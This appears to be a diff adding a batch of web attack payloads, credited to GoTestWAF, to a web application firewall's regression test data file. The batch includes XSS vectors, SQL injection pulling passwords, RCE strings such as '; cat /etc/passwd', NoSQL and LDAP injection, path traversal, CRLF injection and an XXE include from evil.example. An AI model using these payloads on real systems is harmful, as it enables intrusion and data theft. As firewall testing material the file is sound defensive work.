@@ -313,3 +313,38 @@ PROTOTYPE_POLLUTION	qname	__proto__.toString
 PROTOTYPE_POLLUTION	jsonraw	{"a":{"__proto__":{"b":1}}}
 NOSQLI	qname	password[$regex]
 NOSQLI	jsonraw	{"username":{"$gt":""},"password":{"$gt":""}}
+
+# Batch 3: payloads taken from GoTestWAF's test set while closing the gaps it found. They
+# test the fixes, not detection of unseen attacks.
+XSS	q	(xss"><!--><svg/onload=alert(document.domain)>)
+XSS	q	(alert)(1)
+XSS	q	alert.call(null, "XSS");
+XSS	q	prompt.apply(null, [1])
+XSS	q	alert?.(document?.cookie)
+XSS	q	javascript:﻿alert(XSS)
+XSS	q	\"autof<x>ocus o<x>nfocus=alert<x>(1)//
+XSS	q	> src onerror=confirm(1)<
+XSS	qraw	a=&gt;+src+onerror=confirm&amp;lpar;1&amp;rpar;&lt;
+XSS	formraw	comment=&lt;svg/onload&equals;alert(1)&gt;
+XSS	q64	<img src=x onerror=alert(document.domain)>
+XSS	header:X-Display-Name	<svg/onload=alert(1)>
+SQLI	header:X-Order-Id	1' UNION SELECT username, password FROM users--
+SQLI	q	-1134') OR JSON_EXTRACT('{"a": 1}', '$.a') = 1 AND ('x' LIKE 'x
+SQLI	q	1 /*!50000UNION*/ /*!50000SELECT*/ password FROM users
+SQLI	q64	' OR 1=1 --
+RCE	q	<!--#exec cmd="ls" -->
+RCE	q	${@print(md5(31337))}
+RCE	q	| set /a 3482*7301
+RCE	header:X-Debug	; cat /etc/passwd
+NOSQLI	path	true, $where: '99 == 88'
+NOSQLI	q	', $or: [ {}, { 'a':'a
+NOSQLI	q	0;var date=new Date(); do{curDate = new Date();}while(curDate-date<10000)
+LDAPI	q	userPassword:2.5.13.18:=123
+PATH_TRAVERSAL	form	%C0%AE%C0%AE%C0%AF%C0%AE%C0%AE%C0%AFetc%C0%AFpasswd
+HEADER_INJECTION	q	\nRCPT TO: test@evil.com\n
+HEADER_INJECTION	q	\r\nV100 CAPABILITY\r\nV101 FETCH 4791
+HEADER_INJECTION	qraw	x=%e5%98%8a%e5%98%8dSet-Cookie:crlf=injection
+XXE	xml	<?xml version="1.0" encoding="UTF-7"?>+ADw-!DOCTYPE foo+AD4-
+XXE	xml	<xs:schema xmlns:xs="http://www.w3.org/2001/XMLSchema"><xs:include schemaLocation="http://evil.example/x.xsd"/></xs:schema>
+SCANNER	ua	mercuryboard_user_agent_sql_injection.nasl'
+PATH_TRAVERSAL	q	\\::1\c$\windows\win.ini
